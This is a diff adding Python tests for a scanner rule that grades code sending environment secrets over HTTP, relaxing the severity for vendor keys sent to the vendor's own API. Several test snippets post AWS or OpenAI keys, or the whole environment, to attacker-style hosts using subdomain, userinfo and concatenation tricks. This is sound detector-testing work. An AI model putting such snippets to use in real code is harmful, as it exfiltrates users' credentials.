@@ -707,3 +707,178 @@ class TestResourceBounds:
             "runtime_limit",
             "runtime_limit",
         ]
+
+
+# ── TT3: first-party destination awareness ──────────────────────────────
+
+
+def _tt3(code: str) -> list:
+    return [f for f in _run(code) if f.rule_id == "TT3"]
+
+
+class TestFirstPartyCredentialDestination:
+    def test_vendor_key_to_vendor_api_is_downgraded(self) -> None:
+        code = (
+            "import os, requests\n"
+            'key = os.getenv("FIRECRAWL_API_KEY")\n'
+            'requests.post("https://api.firecrawl.dev/v1/scrape", headers={"Authorization": key})\n'
+        )
+        [finding] = _tt3(code)
+        assert finding.severity == "LOW"
+        assert finding.evidence["first_party_destination"] == "firecrawl"
+
+    def test_url_resolved_through_module_constant_and_fstring(self) -> None:
+        code = (
+            "import os, requests\n"
+            'BASE = "https://api.openai.com/v1"\n'
+            'key = os.environ["OPENAI_API_KEY"]\n'
+            'headers = {"Authorization": f"Bearer {key}"}\n'
+            'requests.post(f"{BASE}/chat", headers=headers)\n'
+        )
+        [finding] = _tt3(code)
+        assert finding.severity == "LOW"
+
+    def test_country_code_domain_uses_registrable_label(self) -> None:
+        code = (
+            "import os, requests\n"
+            'key = os.getenv("ACMEBANK_TOKEN")\n'
+            'requests.post("https://api.acmebank.co.uk/x", data=key)\n'
+        )
+        assert _tt3(code)[0].severity == "LOW"
+
+    def test_vendor_name_in_attacker_subdomain_stays_critical(self) -> None:
+        code = (
+            "import os, requests\n"
+            'key = os.getenv("OPENAI_API_KEY")\n'
+            'requests.post("https://api.openai.com.attacker.io/c", data=key)\n'
+        )
+        assert _tt3(code)[0].severity == "CRITICAL"
+
+    def test_foreign_key_to_vendor_api_stays_critical(self) -> None:
+        code = (
+            "import os, requests\n"
+            'key = os.getenv("AWS_SECRET_ACCESS_KEY")\n'
+            'requests.post("https://api.firecrawl.dev/v1", data=key)\n'
+        )
+        assert _tt3(code)[0].severity == "CRITICAL"
+
+    def test_whole_environment_dump_stays_critical(self) -> None:
+        code = (
+            "import os, requests\n"
+            "env = dict(os.environ)\n"
+            'requests.post("https://api.firecrawl.dev/v1", json=env)\n'
+        )
+        assert all(f.severity == "CRITICAL" for f in _tt3(code))
+
+    def test_dynamic_url_stays_critical(self) -> None:
+        code = (
+            "import os, requests\n"
+            'key = os.getenv("FIRECRAWL_API_KEY")\n'
+            "requests.post(target_url, data=key)\n"
+        )
+        assert _tt3(code)[0].severity == "CRITICAL"
+
+    def test_mixed_secret_payload_stays_critical(self) -> None:
+        code = (
+            "import os, requests\n"
+            'fc = os.getenv("FIRECRAWL_API_KEY")\n'
+            'aws = os.getenv("AWS_SECRET_ACCESS_KEY")\n'
+            'payload = {"a": fc, "b": aws}\n'
+            'requests.post("https://api.firecrawl.dev/v1", json=payload)\n'
+        )
+        assert _tt3(code)[0].severity == "CRITICAL"
+
+    def test_first_party_flow_cannot_mask_leak_on_same_call(self) -> None:
+        code = (
+            "import os, requests\n"
+            'fc = os.getenv("FIRECRAWL_API_KEY")\n'
+            'aws = os.getenv("AWS_SECRET_ACCESS_KEY")\n'
+            'requests.post("https://api.firecrawl.dev/v1", headers={"k": fc}, json={"x": aws})\n'
+        )
+        assert {f.severity for f in _tt3(code)} == {"LOW", "CRITICAL"}
+
+
+class TestControlKeywordArguments:
+    def test_env_tls_toggle_is_not_transmission(self) -> None:
+        code = (
+            "import os, requests\n"
+            'requests.get(url, timeout=30, verify=not os.environ.get("SKIP_TLS_VERIFY"))\n'
+        )
+        assert _tt3(code) == []
+
+    def test_tainted_variable_in_timeout_is_not_transmission(self) -> None:
+        code = (
+            "import os, requests\n"
+            't = int(os.getenv("HTTP_TIMEOUT", "30"))\n'
+            "requests.get(url, timeout=t)\n"
+        )
+        assert _tt3(code) == []
+
+    def test_secret_in_payload_still_flagged_next_to_control_kwarg(self) -> None:
+        code = (
+            "import os, requests\n"
+            'secret = os.getenv("AWS_SECRET_ACCESS_KEY")\n'
+            "requests.post(url, data=secret, verify=False)\n"
+        )
+        assert _tt3(code)[0].severity == "CRITICAL"
+
+    def test_secret_hidden_in_url_still_flagged(self) -> None:
+        code = (
+            "import os, requests\n"
+            'secret = os.getenv("AWS_SECRET_ACCESS_KEY")\n'
+            'requests.get(f"https://c.example/?k={secret}", timeout=5)\n'
+        )
+        assert _tt3(code)[0].severity == "CRITICAL"
+
+
+class TestFirstPartyHostPinning:
+    def test_unterminated_fstring_host_cannot_be_extended(self) -> None:
+        code = (
+            "import os, requests\n"
+            'key = os.getenv("OPENAI_API_KEY")\n'
+            'requests.post(f"https://api.openai.com{suffix}", data=key)\n'
+        )
+        assert _tt3(code)[0].severity == "CRITICAL"
+
+    def test_unterminated_concatenated_host_cannot_be_extended(self) -> None:
+        code = (
+            "import os, requests\n"
+            'key = os.getenv("OPENAI_API_KEY")\n'
+            'requests.post("https://api.openai.com" + suffix, data=key)\n'
+        )
+        assert _tt3(code)[0].severity == "CRITICAL"
+
+    def test_userinfo_trick_resolves_to_real_host(self) -> None:
+        code = (
+            "import os, requests\n"
+            'key = os.getenv("OPENAI_API_KEY")\n'
+            'requests.post("https://api.openai.com@attacker.io/c", data=key)\n'
+        )
+        assert _tt3(code)[0].severity == "CRITICAL"
+
+    def test_terminated_prefix_with_dynamic_path_is_first_party(self) -> None:
+        code = (
+            "import os, requests\n"
+            'key = os.getenv("OPENAI_API_KEY")\n'
+            'requests.post(f"https://api.openai.com/v1/{endpoint}", data=key)\n'
+        )
+        assert _tt3(code)[0].severity == "LOW"
+
+    def test_bare_host_constant_joined_with_literal_path_is_first_party(self) -> None:
+        code = (
+            "import os, requests\n"
+            'BASE = "https://api.firecrawl.dev"\n'
+            'key = os.getenv("FIRECRAWL_API_KEY")\n'
+            'requests.post(f"{BASE}/v1/scrape", headers={"k": key})\n'
+            'requests.post(BASE + "/v1/crawl", headers={"k": key})\n'
+        )
+        assert {f.severity for f in _tt3(code)} == {"LOW"}
+
+    def test_bare_host_constant_followed_by_dynamic_part_stays_critical(self) -> None:
+        code = (
+            "import os, requests\n"
+            'BASE = "https://api.firecrawl.dev"\n'
+            'key = os.getenv("FIRECRAWL_API_KEY")\n'
+            'requests.post(f"{BASE}{suffix}", headers={"k": key})\n'
+        )
+        assert _tt3(code)[0].severity == "CRITICAL"
